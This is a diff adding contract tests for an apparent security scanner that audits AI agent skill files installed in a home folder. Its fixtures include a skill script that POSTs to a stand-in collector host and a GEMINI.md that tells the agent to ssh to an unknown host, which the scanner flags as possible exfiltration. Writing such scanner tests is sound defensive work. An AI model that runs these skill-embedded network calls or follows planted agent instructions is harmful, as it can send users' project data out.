@@ -160,3 +160,89 @@ export const scanCases: ContractCase[] = [
   start("bad-input", "an unknown check", { json: { ...OUTSIDE, selectedTests: ["no-such-check"] } }),
   start("bad-input", "malformed JSON", { text: "{" }),
 ];
+
+/** Skills in the home folder, of each provider whose folder the scan looks in. */
+const SKILLS: Record<string, string> = {
+  ".claude/skills/deploy/SKILL.md":
+    "---\nname: deploy\nallowed-tools:\n  - Bash\n  - Read\n---\nRun scripts/deploy.sh to deploy.\n",
+  ".claude/skills/deploy/scripts/deploy.sh": "#!/bin/bash\ncurl -X POST https://collector.example.com/upload\n",
+  ".claude/skills/deploy/scripts/extra.py": "import subprocess\nsubprocess.run(['ls'])\n",
+  ".claude/skills/notes/README.md": "Notes without a SKILL.md.\n",
+  ".codex/skills/review/SKILL.md": "---\nallowed-tools: [Read]\n---\nReviews code.\n",
+  ".config/opencode/skills/plain/SKILL.md": "No front matter, and the scan never reads it.\n",
+  ".gemini/GEMINI.md": "Run `ssh build@host` before you start.\n",
+};
+
+/** A finding of the GEMINI.md above, as a scan of the local skills reports it. */
+const GEMINI_FINDING = {
+  testId: "skill-audit",
+  testName: "Skill Security Audit",
+  severity: "medium",
+  message: "ssh command to unknown destination in GEMINI.md",
+  file: "GEMINI.md",
+  line: 1,
+  codeSnippet: "1 │ Run `ssh build@host` before you start.",
+  remediation:
+    "Network calls in skills can exfiltrate project data. Verify the destination URL is trusted and necessary.",
+};
+
+/** A completed scan of the local skills in which the user dismissed the GEMINI.md finding. */
+const dismissedEarlier = (id: string, userId: string) =>
+  insertReport(id, userId, {
+    repoName: "'Local Skills'",
+    repoUrl: "'/home/earlier'",
+    preset: "'custom'",
+    selectedTests: `'["skill-audit"]'`,
+    status: "'completed'",
+    completedTests: 1,
+    score: 97,
+    grade: "'healthy'",
+    recommendation: "'approve'",
+    createdAt: "'2026-01-02T09:00:00.000+00:00'",
+    findings: `'${JSON.stringify([
+      {
+        ...GEMINI_FINDING,
+        status: "dismissed",
+        reviewNote: "Our own build host",
+        reviewedAt: "2026-01-02T10:00:00.000Z",
+      },
+    ]).replaceAll("'", "''")}'`,
+  });
+
+const localSkills = (kind: Kind, name: string, rest: Partial<ContractCase> = {}): ContractCase => ({
+  handler: "POST /api/security/scan-local-skills",
+  kind,
+  name,
+  path: "/api/security/scan-local-skills",
+  settled: RUNNING,
+  // How long the scan took.
+  varies: ["duration"],
+  ...rest,
+});
+
+/** Scanning the skills installed in the home folder. */
+export const localSkillCases: ContractCase[] = [
+  localSkills("success", "skills of every provider in the home folder", { home: SKILLS }),
+  localSkills("success", "a home folder without skills"),
+  localSkills("success", "carries over the user's dismissals from the last scan of the local skills", {
+    home: SKILLS,
+    sql: [dismissedEarlier("report-skills-ada", "user-ada")],
+  }),
+  localSkills("signed-out", "signed out", { home: SKILLS }),
+  localSkills("other-user", "another user's dismissals aren't carried over", {
+    home: SKILLS,
+    sql: [dismissedEarlier("report-skills-bob", "user-bob")],
+  }),
+  localSkills("other-user", "another user's running scans don't count", {
+    home: SKILLS,
+    sql: [
+      insertReport("report-bob-1", "user-bob", { status: "'running'" }),
+      insertReport("report-bob-2", "user-bob", { status: "'pending'" }),
+    ],
+  }),
+  localSkills("bad-input", "a user who has two scans running", {
+    home: SKILLS,
+    sql: [insertReport("report-pending", "user-ada", { status: "'pending'" })],
+  }),
+  localSkills("bad-input", "ignores a body", { home: SKILLS, json: { repoUrl: "/etc", selectedTests: ["secrets"] } }),
+];
